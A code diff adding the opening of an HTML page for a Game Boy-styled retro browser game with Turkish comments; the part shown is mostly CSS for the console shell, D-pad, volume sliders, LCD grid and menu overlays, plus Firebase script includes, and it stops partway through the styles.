@@ -1,0 +1,2260 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>SECOVVV — Usta İşi Oyma Ceviz Matris (v43.0 • Özgün Ahşap Menü Tasarımı)</title>
+<script src="https://www.gstatic.com/firebasejs/10.12.2/firebase-app-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/10.12.2/firebase-database-compat.js"></script>
+<style>
+  :root {
+    --ov-bg: rgba(20, 59, 30, 0.94);
+    --ov-accent: #c5de34;
+    --ov-contrast: #143b1e;
+    --shell-base: #d4d1c7;
+    --shell-light: #e2dfd5;
+    --shell-dark: #b6b3a8;
+    --shell-edge: #939085;
+    --bezel-top: #74727b;
+    --bezel-bot: #5c5b63;
+    --ink-color: #242d6e;
+    --ab-top: #a22758;
+    --ab-mid: #7f1741;
+    --ab-bot: #520c28;
+    --groove-dark: rgba(52, 50, 44, 0.34);
+    --groove-light: rgba(255, 255, 255, 0.52);
+    --lcd-gap-light: rgba(138, 166, 30, 0.36);
+    --lcd-gap-dark: rgba(18, 46, 18, 0.13);
+  }
+
+  * {
+    box-sizing: border-box;
+    user-select: none;
+    -webkit-user-select: none;
+    touch-action: manipulation;
+  }
+
+  body {
+    margin: 0;
+    min-height: 100vh;
+    background: radial-gradient(circle at 50% 22%, #242936 0%, #10131a 100%);
+    font-family: 'Courier New', Courier, monospace;
+    color: #e8ecf4;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    padding: 12px 14px;
+    gap: 12px;
+  }
+
+  .swatch {
+    width: 10px;
+    height: 10px;
+    border-radius: 3px;
+    display: inline-block;
+    border: 1px solid currentColor;
+    flex-shrink: 0;
+  }
+
+  /* =========================================================================
+     ORİJİNAL 1989 NINTENDO GAME BOY (DMG-01) FİZİKSEL GÖVDE & ABS PLASTİK DOKU
+  ========================================================================= */
+  .console-shell {
+    position: relative;
+    width: 100%;
+    max-width: 424px;
+    border-radius: 15px 15px 76px 15px;
+    background:
+      linear-gradient(155deg, var(--shell-light) 0%, var(--shell-base) 42%, var(--shell-dark) 100%);
+    border: 2px solid var(--shell-edge);
+    padding: 0 22px 20px;
+    box-shadow:
+      -12px 24px 48px rgba(0, 0, 0, 0.68),
+      0 6px 14px rgba(0, 0, 0, 0.45),
+      inset 3px 3px 5px rgba(255, 255, 255, 0.58),
+      inset -4px -5px 10px rgba(0, 0, 0, 0.22);
+    overflow: hidden;
+    transition: background 0.3s, border-color 0.3s;
+  }
+
+  /* HAFİF ABS PLASTİK DOKUSU (Mobil GPU dostu, SVG feTurbulence / mix-blend-mode repaint yükü yok) */
+  .console-shell::before {
+    content: '';
+    position: absolute;
+    inset: 0;
+    border-radius: inherit;
+    pointer-events: none;
+    z-index: 1;
+    opacity: 0.14;
+    background-image:
+      radial-gradient(rgba(0, 0, 0, 0.32) 0.55px, transparent 0.55px),
+      radial-gradient(rgba(255, 255, 255, 0.28) 0.55px, transparent 0.55px);
+    background-size: 4px 4px;
+    background-position: 0 0, 2px 2px;
+  }
+
+  /* İnce plastik yüzey parıltısı */
+  .console-shell::after {
+    content: '';
+    position: absolute;
+    inset: 0;
+    border-radius: inherit;
+    pointer-events: none;
+    z-index: 1;
+    background:
+      radial-gradient(ellipse at 25% 18%, rgba(255, 255, 255, 0.26) 0%, transparent 55%),
+      radial-gradient(ellipse at 85% 92%, rgba(0, 0, 0, 0.14) 0%, transparent 50%);
+  }
+
+  .shell-inner {
+    position: relative;
+    z-index: 2;
+  }
+
+  /* ÜST KAPAK OLUKLARI VE GÖMÜLÜ ◄ OFF•ON ► GÜÇ ANAHTARI */
+  .top-grooves {
+    position: relative;
+    margin: 0 -22px 13px;
+    height: 28px;
+    border-bottom: 2px solid var(--groove-dark);
+    box-shadow: 0 1px 0 var(--groove-light);
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    gap: 8px;
+    padding: 0 22px;
+  }
+
+  .top-grooves::before,
+  .top-grooves::after {
+    content: '';
+    position: absolute;
+    top: 0;
+    bottom: 0;
+    width: 2px;
+    background: var(--groove-dark);
+    box-shadow: 1px 0 0 var(--groove-light);
+  }
+
+  .top-grooves::before { left: 26px; }
+  .top-grooves::after  { right: 26px; }
+
+  .embossed-power {
+    margin-left: 16px;
+    padding: 3px 10px;
+    border-radius: 999px;
+    border: 1px solid rgba(0, 0, 0, 0.2);
+    background: rgba(0, 0, 0, 0.055);
+    box-shadow: inset 1px 1px 2px rgba(0, 0, 0, 0.22), 0 1px 0 rgba(255, 255, 255, 0.52);
+    color: rgba(58, 56, 48, 0.85);
+    font-family: Arial, Helvetica, sans-serif;
+    font-size: 8.5px;
+    font-weight: 800;
+    letter-spacing: 0.7px;
+    cursor: pointer;
+    transition: background 0.15s, color 0.15s, box-shadow 0.2s, border-color 0.2s;
+  }
+
+  .embossed-power:hover {
+    background: rgba(0, 0, 0, 0.11);
+  }
+
+  .embossed-power.off-pulse {
+    border-color: rgba(180, 50, 35, 0.45);
+    animation: dmgPowerPulse 1.9s ease-in-out infinite;
+  }
+
+  .embossed-power.on {
+    color: #166534;
+    border-color: rgba(22, 101, 52, 0.45);
+    background: rgba(34, 197, 94, 0.12);
+    animation: none;
+  }
+
+  @keyframes dmgPowerPulse {
+    0%, 100% { box-shadow: inset 1px 1px 2px rgba(0,0,0,0.22), 0 0 0 rgba(220, 60, 40, 0); }
+    50%      { box-shadow: inset 1px 1px 2px rgba(0,0,0,0.22), 0 0 10px rgba(220, 60, 40, 0.55); }
+  }
+
+  /* SAĞ ÜST SİMETRİK GLOBAL REKORTMEN TABELASI (◄ OFF•ON ► İLE EŞİT GÖMÜLÜ STİL) */
+  .embossed-record {
+    margin-right: 16px;
+    padding: 3px 10px;
+    border-radius: 999px;
+    border: 1px solid rgba(0, 0, 0, 0.2);
+    background: rgba(0, 0, 0, 0.055);
+    box-shadow: inset 1px 1px 2px rgba(0, 0, 0, 0.22), 0 1px 0 rgba(255, 255, 255, 0.52);
+    color: var(--ink-color);
+    font-family: Arial, Helvetica, sans-serif;
+    font-size: 8.5px;
+    font-weight: 800;
+    letter-spacing: 0.6px;
+    max-width: 196px;
+    overflow: hidden;
+    text-overflow: ellipsis;
+    white-space: nowrap;
+    display: inline-flex;
+    align-items: center;
+    gap: 4px;
+    flex-shrink: 1;
+    transition: opacity 0.2s, color 0.3s;
+  }
+
+  .embossed-power {
+    flex-shrink: 0;
+  }
+
+  /* SAĞ KENAR BEYAZ/KREM BÖLGEDE GÖRÜNMEZ GÖMÜLÜ MÜZİK SES SLIDER'I */
+  .side-vol-zone {
+    position: absolute;
+    right: 2px;
+    top: 48px;
+    width: 20px;
+    height: 224px;
+    z-index: 12;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    cursor: ns-resize;
+    touch-action: none;
+  }
+
+  .embossed-vol-pill {
+    width: 16px;
+    height: 100%;
+    padding: 7px 0;
+    border-radius: 999px;
+    border: 1px solid rgba(0, 0, 0, 0.2);
+    background: rgba(0, 0, 0, 0.055);
+    box-shadow: inset 1px 1px 2px rgba(0, 0, 0, 0.22), 0 1px 0 rgba(255, 255, 255, 0.52);
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: space-between;
+    gap: 4px;
+    opacity: 0;
+    transform: translateX(3px);
+    transition: opacity 0.2s ease, transform 0.2s ease, background 0.15s;
+    pointer-events: auto;
+  }
+
+  .side-vol-zone:hover .embossed-vol-pill,
+  .side-vol-zone.dragging .embossed-vol-pill,
+  .side-vol-zone.show-temp .embossed-vol-pill {
+    opacity: 1;
+    transform: translateX(0);
+  }
+
+  .side-vol-zone.dragging .embossed-vol-pill {
+    background: rgba(0, 0, 0, 0.1);
+  }
+
+  .vol-sign {
+    font-family: Arial, Helvetica, sans-serif;
+    font-size: 6.5px;
+    font-weight: 900;
+    line-height: 1;
+    color: var(--ink-color);
+    opacity: 0.8;
+    pointer-events: none;
+  }
+
+  .vol-track {
+    position: relative;
+    flex: 1;
+    width: 5px;
+    border-radius: 999px;
+    background: rgba(0, 0, 0, 0.16);
+    box-shadow: inset 1px 1px 2px rgba(0, 0, 0, 0.35), 0 1px 0 rgba(255, 255, 255, 0.45);
+    margin: 2px 0;
+  }
+
+  .vol-fill {
+    position: absolute;
+    left: 0;
+    right: 0;
+    bottom: 0;
+    height: 55%;
+    border-radius: 999px;
+    background: var(--ink-color);
+    opacity: 0.78;
+    pointer-events: none;
+  }
+
+  .vol-thumb {
+    position: absolute;
+    left: 50%;
+    bottom: 55%;
+    width: 11px;
+    height: 11px;
+    border-radius: 50%;
+    transform: translate(-50%, 50%);
+    background: radial-gradient(circle at 35% 30%, var(--shell-light) 0%, var(--shell-base) 58%, var(--shell-edge) 100%);
+    border: 1.5px solid var(--ink-color);
+    box-shadow: 0 1px 3px rgba(0, 0, 0, 0.45), inset 0 1px 1px rgba(255, 255, 255, 0.65);
+    pointer-events: none;
+    transition: transform 0.08s ease;
+  }
+
+  .side-vol-zone.dragging .vol-thumb {
+    transform: translate(-50%, 50%) scale(1.16);
+  }
+
+  .vol-pct-badge {
+    position: absolute;
+    right: 22px;
+    bottom: 55%;
+    transform: translateY(50%) translateX(4px);
+    padding: 3px 8px;
+    border-radius: 999px;
+    border: 1px solid rgba(0, 0, 0, 0.24);
+    background: var(--shell-base);
+    box-shadow: inset 1px 1px 2px rgba(0, 0, 0, 0.18), 0 2px 7px rgba(0, 0, 0, 0.38);
+    color: var(--ink-color);
+    font-family: Arial, Helvetica, sans-serif;
+    font-size: 9px;
+    font-weight: 800;
+    letter-spacing: 0.5px;
+    white-space: nowrap;
+    opacity: 0;
+    pointer-events: none;
+    transition: opacity 0.18s ease, transform 0.18s ease;
+  }
+
+  .side-vol-zone:hover .vol-pct-badge,
+  .side-vol-zone.dragging .vol-pct-badge,
+  .side-vol-zone.show-temp .vol-pct-badge {
+    opacity: 1;
+    transform: translateY(50%) translateX(0);
+  }
+
+  /* SOL KENAR BEYAZ/KREM BÖLGEDE GÖRÜNMEZ GÖMÜLÜ EFEKT SES SLIDER'I */
+  .side-vol-zone.left {
+    right: auto;
+    left: 2px;
+  }
+
+  .side-vol-zone.left .embossed-vol-pill {
+    transform: translateX(-3px);
+  }
+
+  .side-vol-zone.left:hover .embossed-vol-pill,
+  .side-vol-zone.left.dragging .embossed-vol-pill,
+  .side-vol-zone.left.show-temp .embossed-vol-pill {
+    transform: translateX(0);
+  }
+
+  .side-vol-zone.left .vol-pct-badge {
+    right: auto;
+    left: 22px;
+    transform: translateY(50%) translateX(-4px);
+  }
+
+  .side-vol-zone.left:hover .vol-pct-badge,
+  .side-vol-zone.left.dragging .vol-pct-badge,
+  .side-vol-zone.left.show-temp .vol-pct-badge {
+    transform: translateY(50%) translateX(0);
+  }
+
+  /* EKRAN ÇERÇEVESİ (ORİJİNAL DMG-01 FÜME GRİ LENS) */
+  .screen-bezel {
+    background: linear-gradient(160deg, var(--bezel-top) 0%, var(--bezel-bot) 100%);
+    border-radius: 12px 12px 44px 12px;
+    padding: 10px 26px 18px 12px;
+    border: 1.5px solid rgba(0, 0, 0, 0.36);
+    box-shadow:
+      inset 0 2px 4px rgba(255, 255, 255, 0.18),
+      inset 0 -2px 5px rgba(0, 0, 0, 0.32),
+      0 1px 0 rgba(255, 255, 255, 0.45);
+    position: relative;
+  }
+
+  .bezel-header {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    font-family: Arial, Helvetica, sans-serif;
+    font-size: 7.4px;
+    font-weight: 700;
+    letter-spacing: 0.65px;
+    color: #d6d6dc;
+    margin-bottom: 9px;
+    padding-left: 2px;
+  }
+
+  .bezel-lines {
+    flex: 1;
+    height: 6px;
+    margin: 0 7px;
+    border-top: 2px solid #80234d;
+    border-bottom: 2px solid #2b3878;
+  }
+
+  .bezel-lines.right-short {
+    flex: 0 0 34px;
+    margin-right: 0;
+  }
+
+  .bezel-body {
+    display: flex;
+    align-items: center;
+    gap: 10px;
+  }
+
+  .battery-col {
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    gap: 5px;
+    width: 34px;
+    flex-shrink: 0;
+    margin-top: -26px;
+  }
+
+  .battery-led {
+    width: 9px;
+    height: 9px;
+    border-radius: 50%;
+    background: radial-gradient(circle at 35% 32%, #fff0a6 0%, #ff3b14 48%, #8f0000 100%);
+    box-shadow: 0 0 7px #ff3b14, 0 0 15px rgba(255, 59, 20, 0.78), inset 0 0 1px #fff;
+    transition: background 0.18s, box-shadow 0.045s linear, filter 0.045s linear;
+    will-change: filter, box-shadow;
+  }
+
+  .battery-led:not(.off) {
+    animation: dmgLedWarmth 3.6s ease-in-out infinite;
+  }
+
+  @keyframes dmgLedWarmth {
+    0%, 100% { opacity: 1; }
+    35%      { opacity: 0.96; }
+    62%      { opacity: 1; }
+    82%      { opacity: 0.95; }
+  }
+
+  .battery-led.off {
+    background: radial-gradient(circle at 35% 32%, #7d797b 0%, #3d393c 60%, #242124 100%);
+    box-shadow: inset 0 1px 2px rgba(0, 0, 0, 0.85), 0 1px 0 rgba(255, 255, 255, 0.2);
+    animation: none;
+    filter: none;
+    opacity: 1;
+  }
+
+  .battery-label {
+    font-family: Arial, Helvetica, sans-serif;
+    font-size: 6.5px;
+    font-weight: 700;
+    letter-spacing: 0.4px;
+    color: #d0d0d8;
+  }
+
+  .screen-wrap {
+    position: relative;
+    flex: 1;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    background: #143b1e;
+    border: 3px solid #2d2f2b;
+    border-radius: 2px;
+    overflow: hidden;
+    box-shadow:
+      inset 0 3px 8px rgba(0, 0, 0, 0.62),
+      0 1px 0 rgba(255, 255, 255, 0.16);
+  }
+
+  .screen-wrap::after {
+    content: '';
+    position: absolute;
+    inset: 0;
+    pointer-events: none;
+    box-shadow: inset 0 4px 10px rgba(0, 0, 0, 0.34), inset 3px 0 6px rgba(0, 0, 0, 0.22);
+    z-index: 2;
+  }
+
+  canvas#gameCanvas {
+    display: block;
+    width: 100%;
+    height: auto;
+    aspect-ratio: 160 / 144;
+    image-rendering: auto;
+    cursor: pointer;
+  }
+
+  /* MOIRÉ YAPMAYAN VEKTÖREL LCD DOT-MATRIX IZGARASI (HER ZOOM SEVİYESİNDE NET) */
+  .lcd-grid-overlay {
+    position: absolute;
+    inset: 0;
+    pointer-events: none;
+    z-index: 1;
+    background-image:
+      linear-gradient(
+        to right,
+        var(--lcd-gap-dark) 0%,
+        var(--lcd-gap-dark) 25%,
+        transparent 25%,
+        transparent 75%,
+        var(--lcd-gap-light) 75%,
+        var(--lcd-gap-light) 100%
+      ),
+      linear-gradient(
+        to bottom,
+        var(--lcd-gap-dark) 0%,
+        var(--lcd-gap-dark) 25%,
+        transparent 25%,
+        transparent 75%,
+        var(--lcd-gap-light) 75%,
+        var(--lcd-gap-light) 100%
+      );
+    background-size: calc(100% / 160) calc(100% / 144);
+    background-position: 0 0;
+    transition: opacity 0.15s;
+  }
+
+  .lcd-grid-overlay.lcd-off-phase {
+    opacity: 0.42;
+  }
+
+  /* PAUSE / GAME OVER / VICTORY / SELECT AYARLAR OVERLAY */
+  .overlay {
+    position: absolute;
+    inset: 0;
+    background: var(--ov-bg);
+    color: var(--ov-accent);
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    padding: 8px 10px;
+    text-align: center;
+    z-index: 5;
+    backdrop-filter: blur(2px);
+    overflow-y: auto;
+  }
+
+  .hidden, .overlay.hidden { display: none !important; }
+
+  .overlay h1 {
+    margin: 0 0 2px;
+    font-size: clamp(14px, 3.6vw, 19px);
+    letter-spacing: 2.5px;
+    text-shadow: 2px 2px 0 rgba(0, 0, 0, 0.55);
+  }
+
+  .overlay .subtitle {
+    font-size: 8.5px;
+    letter-spacing: 0.8px;
+    opacity: 0.9;
+    margin-bottom: 6px;
+  }
+
+  .overlay-stats {
+    margin-bottom: 10px;
+    font-size: 11px;
+    line-height: 1.7;
+  }
+
+  .overlay-actions {
+    display: flex;
+    flex-wrap: wrap;
+    gap: 8px;
+    justify-content: center;
+  }
+
+  .options-view {
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    width: 100%;
+  }
+
+  .options-view.hidden { display: none; }
+
+  .options-list {
+    display: flex;
+    flex-direction: column;
+    gap: 3px;
+    width: 100%;
+    max-width: 232px;
+    margin-bottom: 6px;
+  }
+
+  .opt-item {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    padding: 3px 7px;
+    border: 1.5px solid var(--ov-accent);
+    border-radius: 5px;
+    background: rgba(0, 0, 0, 0.28);
+    color: var(--ov-accent);
+    font-family: inherit;
+    font-size: 9.5px;
+    font-weight: 900;
+    letter-spacing: 0.4px;
+    cursor: pointer;
+    transition: background 0.1s, color 0.1s, transform 0.08s;
+  }
+
+  .opt-item.selected {
+    background: var(--ov-accent);
+    color: var(--ov-contrast);
+    transform: scale(1.025);
+    box-shadow: 0 2px 0 rgba(0, 0, 0, 0.45);
+  }
+
+  .opt-left {
+    display: flex;
+    align-items: center;
+    gap: 6px;
+    overflow: hidden;
+    white-space: nowrap;
+  }
+
+  .opt-badge {
+    padding: 1px 5px;
+    border-radius: 4px;
+    font-size: 9px;
+    border: 1.5px solid currentColor;
+    flex-shrink: 0;
+  }
+
+  .start-btn {
+    border: 2px solid var(--ov-accent);
+    background: var(--ov-accent);
+    color: var(--ov-contrast);
+    font-family: inherit;
+    font-size: 10.5px;
+    font-weight: 900;
+    letter-spacing: 1.1px;
+    padding: 5px 14px;
+    border-radius: 5px;
+    cursor: pointer;
+    box-shadow: 0 3px 0 rgba(0, 0, 0, 0.5);
+    transition: transform 0.1s, filter 0.12s;
+  }
+
+  .start-btn.secondary {
+    background: rgba(0, 0, 0, 0.28);
+    color: var(--ov-accent);
+  }
+
+  .start-btn.ov-selected {
+    transform: scale(1.06);
+    box-shadow: 0 0 0 2px rgba(0, 0, 0, 0.55), 0 0 0 3.5px var(--ov-accent), 0 3px 0 rgba(0, 0, 0, 0.5);
+  }
+  .start-btn.ov-selected::before {
+    content: '▸ ';
+  }
+
+  .start-btn:hover { filter: brightness(1.08); }
+  .start-btn:active { transform: translateY(2px); box-shadow: 0 1px 0 rgba(0, 0, 0, 0.5); }
+
+  /* ŞİFRE & 2P LOBİ GİRİŞ ALANLARI */
+  .retro-input {
+    width: 100%;
+    max-width: 196px;
+    padding: 5px 8px;
+    border: 2px solid var(--ov-accent);
+    border-radius: 5px;
+    background: rgba(0, 0, 0, 0.42);
+    color: var(--ov-accent);
+    font-family: inherit;
+    font-size: 13px;
+    font-weight: 900;
+    letter-spacing: 3px;
+    text-align: center;
+    outline: none;
+    margin-bottom: 6px;
+  }
+
+  .retro-input.ov-selected,
+  .retro-input:focus {
+    background: rgba(0, 0, 0, 0.62);
+    box-shadow: 0 0 0 2px rgba(0, 0, 0, 0.55), 0 0 0 3.5px var(--ov-accent);
+    transform: scale(1.03);
+  }
+
+  .retro-input::placeholder {
+    color: var(--ov-accent);
+    opacity: 0.45;
+    letter-spacing: 1px;
+    font-size: 10px;
+  }
+
+  .retro-msg {
+    min-height: 14px;
+    font-size: 9.5px;
+    font-weight: 900;
+    letter-spacing: 0.6px;
+    margin-bottom: 6px;
+  }
+
+  .mp-room-code {
+    font-size: 22px;
+    font-weight: 900;
+    letter-spacing: 5px;
+    padding: 4px 12px;
+    border: 2px dashed var(--ov-accent);
+    border-radius: 6px;
+    margin: 4px 0 6px;
+    background: rgba(0, 0, 0, 0.32);
+  }
+
+  .mp-row {
+    display: flex;
+    gap: 6px;
+    width: 100%;
+    max-width: 224px;
+    justify-content: center;
+    margin-bottom: 6px;
+  }
+
+  .mp-row .retro-input {
+    margin-bottom: 0;
+    max-width: 112px;
+    font-size: 12px;
+    letter-spacing: 2px;
+  }
+
+  .mp-mini-lbl {
+    font-size: 9px;
+    font-weight: 800;
+    letter-spacing: 0.8px;
+    opacity: 0.88;
+    margin-bottom: 3px;
+  }
+
+  /* ORİJİNAL LACİVERT "Nintendo GAME BOY TM" LOGOSU */
+  .brand-row {
+    margin: 9px 0 0 2px;
+    display: flex;
+    align-items: baseline;
+    gap: 5px;
+    color: var(--ink-color);
+  }
+
+  .brand-nintendo {
+    font-family: Arial, Helvetica, sans-serif;
+    font-weight: 900;
+    font-size: 12.5px;
+    letter-spacing: -0.2px;
+  }
+
+  .brand-gameboy {
+    font-family: 'Trebuchet MS', Arial, sans-serif;
+    font-weight: 800;
+    font-style: italic;
+    font-size: 20px;
+    letter-spacing: 0.6px;
+    line-height: 1;
+  }
+
+  .brand-tm {
+    font-family: Arial, Helvetica, sans-serif;
+    font-size: 7.5px;
+    font-weight: 800;
+    margin-left: -3px;
+  }
+
+  /* =========================================================================
+     KONTROL BÖLÜMÜ: D-PAD (SOL) + GÖMÜLÜ B/A YUVASI (SAĞ)
+  ========================================================================= */
+  .controls-area {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    margin-top: 26px;
+    padding: 0 4px 0 8px;
+  }
+
+  .dpad-well {
+    position: relative;
+    padding: 9px;
+    border-radius: 50%;
+    perspective: 260px;
+    background: radial-gradient(circle at 52% 52%, rgba(0, 0, 0, 0.14) 0%, rgba(0, 0, 0, 0.08) 60%, transparent 72%);
+    box-shadow:
+      inset 1px 2px 5px rgba(0, 0, 0, 0.14),
+      0 1px 0 rgba(255, 255, 255, 0.42);
+  }
+
+  .dpad {
+    display: grid;
+    grid-template-columns: 34px 34px 34px;
+    grid-template-rows: 34px 34px 34px;
+    gap: 0;
+    transform-origin: 50% 50%;
+    transform-style: preserve-3d;
+    transform: rotateX(0deg) rotateY(0deg) translate3d(0, 0, 0);
+    filter: drop-shadow(0 4px 4px rgba(0, 0, 0, 0.52));
+    transition: transform 0.055s cubic-bezier(0.2, 0.85, 0.25, 1);
+    will-change: transform;
+  }
+
+  /* GERÇEK FİZİKSEL TAHTEREVALLİ (ROCKER) EĞİMİ — TEK YÖNLER (Yalnızca GPU transform, filter repaint yok) */
+  .dpad.tilt-up,
+  .dpad:has(#btnUp:active) {
+    transform: rotateX(15deg) translate3d(0, 1px, 0) scale(0.985);
+  }
+
+  .dpad.tilt-down,
+  .dpad:has(#btnDown:active) {
+    transform: rotateX(-15deg) translate3d(0, 2.5px, 0) scale(0.985);
+  }
+
+  .dpad.tilt-left,
+  .dpad:has(#btnLeft:active) {
+    transform: rotateY(-15deg) translate3d(-1px, 1.5px, 0) scale(0.985);
+  }
+
+  .dpad.tilt-right,
+  .dpad:has(#btnRight:active) {
+    transform: rotateY(15deg) translate3d(1px, 1.5px, 0) scale(0.985);
+  }
+
+  /* ÇAPRAZ BASIŞLAR (KLAVYE İLE İKİ YÖN AYNI ANDA) */
+  .dpad.tilt-left.tilt-down  { transform: rotateX(-12deg) rotateY(-12deg) translate3d(-0.8px, 2.2px, 0) scale(0.985); }
+  .dpad.tilt-right.tilt-down { transform: rotateX(-12deg) rotateY(12deg)  translate3d(0.8px, 2.2px, 0)  scale(0.985); }
+  .dpad.tilt-left.tilt-up    { transform: rotateX(12deg)  rotateY(-12deg) translate3d(-0.8px, 1.2px, 0) scale(0.985); }
+  .dpad.tilt-right.tilt-up   { transform: rotateX(12deg)  rotateY(12deg)  translate3d(0.8px, 1.2px, 0)  scale(0.985); }
+
+  .dpad button {
+    width: 34px;
+    height: 34px;
+    padding: 0;
+    margin: 0;
+    background: linear-gradient(145deg, #32353b 0%, #1d1f23 55%, #141518 100%);
+    color: rgba(255, 255, 255, 0.24);
+    border: none;
+    font-size: 11px;
+    font-weight: 900;
+    cursor: pointer;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    position: relative;
+    transition: background 0.055s, box-shadow 0.055s, filter 0.055s;
+  }
+
+  #btnUp {
+    border-radius: 5px 5px 0 0;
+    box-shadow:
+      inset 0 2px 2px rgba(255, 255, 255, 0.2),
+      inset 1.5px 0 2px rgba(255, 255, 255, 0.08),
+      inset -1.5px 0 2px rgba(0, 0, 0, 0.45);
+  }
+  #btnDown {
+    border-radius: 0 0 5px 5px;
+    box-shadow:
+      inset 0 -2px 3px rgba(0, 0, 0, 0.65),
+      inset 1.5px 0 2px rgba(255, 255, 255, 0.07),
+      inset -1.5px 0 2px rgba(0, 0, 0, 0.45);
+  }
+  #btnLeft {
+    border-radius: 5px 0 0 5px;
+    box-shadow:
+      inset 2px 0 2px rgba(255, 255, 255, 0.16),
+      inset 0 2px 2px rgba(255, 255, 255, 0.12),
+      inset 0 -2px 2px rgba(0, 0, 0, 0.5);
+  }
+  #btnRight {
+    border-radius: 0 5px 5px 0;
+    box-shadow:
+      inset -2px 0 3px rgba(0, 0, 0, 0.6),
+      inset 0 2px 2px rgba(255, 255, 255, 0.12),
+      inset 0 -2px 2px rgba(0, 0, 0, 0.5);
+  }
+
+  /* BASILAN KOLUN GÖMÜLME IŞIK & GÖLGESİ */
+  #btnUp:active,
+  #btnUp.pressed {
+    background: linear-gradient(180deg, #0d0e11 0%, #17191d 70%, #1e2024 100%);
+    box-shadow: inset 0 4px 6px rgba(0, 0, 0, 0.85), inset 0 1px 0 rgba(255, 255, 255, 0.04);
+  }
+  #btnDown:active,
+  #btnDown.pressed {
+    background: linear-gradient(0deg, #0c0d10 0%, #16181c 70%, #1e2024 100%);
+    box-shadow: inset 0 -4px 6px rgba(0, 0, 0, 0.88), inset 0 2px 4px rgba(0, 0, 0, 0.55);
+  }
+  #btnLeft:active,
+  #btnLeft.pressed {
+    background: linear-gradient(90deg, #0d0e11 0%, #17191d 70%, #1e2024 100%);
+    box-shadow: inset 4px 1px 6px rgba(0, 0, 0, 0.85), inset 0 -2px 3px rgba(0, 0, 0, 0.55);
+  }
+  #btnRight:active,
+  #btnRight.pressed {
+    background: linear-gradient(270deg, #0c0d10 0%, #16181c 70%, #1e2024 100%);
+    box-shadow: inset -4px 1px 6px rgba(0, 0, 0, 0.85), inset 0 -2px 3px rgba(0, 0, 0, 0.55);
+  }
+
+  /* KARŞI KOLUN HAFİFÇE YUKARI KALKARAK IŞIK ALMASI */
+  .dpad.tilt-up #btnDown,
+  .dpad:has(#btnUp:active) #btnDown {
+    filter: brightness(1.14);
+  }
+  .dpad.tilt-down #btnUp,
+  .dpad:has(#btnDown:active) #btnUp {
+    filter: brightness(1.14);
+  }
+  .dpad.tilt-left #btnRight,
+  .dpad:has(#btnLeft:active) #btnRight {
+    filter: brightness(1.14);
+  }
+  .dpad.tilt-right #btnLeft,
+  .dpad:has(#btnRight:active) #btnLeft {
+    filter: brightness(1.14);
+  }
+
+  #btnUp::after, #btnDown::after {
+    content: '';
+    position: absolute;
+    width: 18px;
+    height: 8px;
+    background: repeating-linear-gradient(
+      to bottom,
+      rgba(0,0,0,0.62) 0px, rgba(0,0,0,0.62) 1px,
+      rgba(255,255,255,0.12) 1px, rgba(255,255,255,0.12) 2px,
+      transparent 2px, transparent 3.5px
+    );
+    transition: transform 0.055s, opacity 0.055s;
+  }
+  #btnUp::after   { top: 5px; }
+  #btnDown::after { bottom: 5px; }
+
+  #btnLeft::after, #btnRight::after {
+    content: '';
+    position: absolute;
+    width: 8px;
+    height: 18px;
+    background: repeating-linear-gradient(
+      to right,
+      rgba(0,0,0,0.62) 0px, rgba(0,0,0,0.62) 1px,
+      rgba(255,255,255,0.12) 1px, rgba(255,255,255,0.12) 2px,
+      transparent 2px, transparent 3.5px
+    );
+    transition: transform 0.055s, opacity 0.055s;
+  }
+  #btnLeft::after  { left: 5px; }
+  #btnRight::after { right: 5px; }
+
+  .dpad button:active::after,
+  .dpad button.pressed::after {
+    opacity: 0.72;
+  }
+
+  .dpad .center-dot {
+    width: 34px;
+    height: 34px;
+    background: linear-gradient(145deg, #25272c 0%, #1a1c20 100%);
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    pointer-events: none;
+  }
+
+  .dpad .center-dot::after {
+    content: '';
+    width: 21px;
+    height: 21px;
+    border-radius: 50%;
+    background: radial-gradient(circle at 62% 62%, #32363d 0%, #0e0f12 100%);
+    box-shadow: inset 0 2px 5px rgba(0, 0, 0, 0.9), 0 1px 0 rgba(255, 255, 255, 0.08);
+    transition: background 0.055s, transform 0.055s;
+  }
+
+  /* MERKEZ OYUKTA IŞIK YANSIMASININ EĞİM YÖNÜNE GÖRE KAYMASI */
+  .dpad.tilt-up .center-dot::after,
+  .dpad:has(#btnUp:active) .center-dot::after {
+    background: radial-gradient(circle at 50% 75%, #343840 0%, #0c0d10 100%);
+  }
+  .dpad.tilt-down .center-dot::after,
+  .dpad:has(#btnDown:active) .center-dot::after {
+    background: radial-gradient(circle at 50% 25%, #343840 0%, #0c0d10 100%);
+  }
+  .dpad.tilt-left .center-dot::after,
+  .dpad:has(#btnLeft:active) .center-dot::after {
+    background: radial-gradient(circle at 75% 50%, #343840 0%, #0c0d10 100%);
+  }
+  .dpad.tilt-right .center-dot::after,
+  .dpad:has(#btnRight:active) .center-dot::after {
+    background: radial-gradient(circle at 25% 50%, #343840 0%, #0c0d10 100%);
+  }
+
+  /* GÖMÜLÜ B & A TUŞLARI */
+  .ab-bay-wrap {
+    transform: rotate(-25deg);
+    margin-right: 4px;
+    margin-top: 8px;
+  }
+
+  .ab-bay {
+    display: flex;
+    align-items: center;
+    gap: 18px;
+    padding: 8px 10px;
+    border-radius: 999px;
+    background: linear-gradient(180deg, rgba(0,0,0,0.11) 0%, rgba(255,255,255,0.12) 100%);
+    box-shadow: inset 1px 2px 4px rgba(0, 0, 0, 0.16), 0 1px 0 rgba(255, 255, 255, 0.45);
+  }
+
+  .ab-btn {
+    width: 46px;
+    height: 46px;
+    border-radius: 50%;
+    border: 1px solid rgba(40, 5, 18, 0.55);
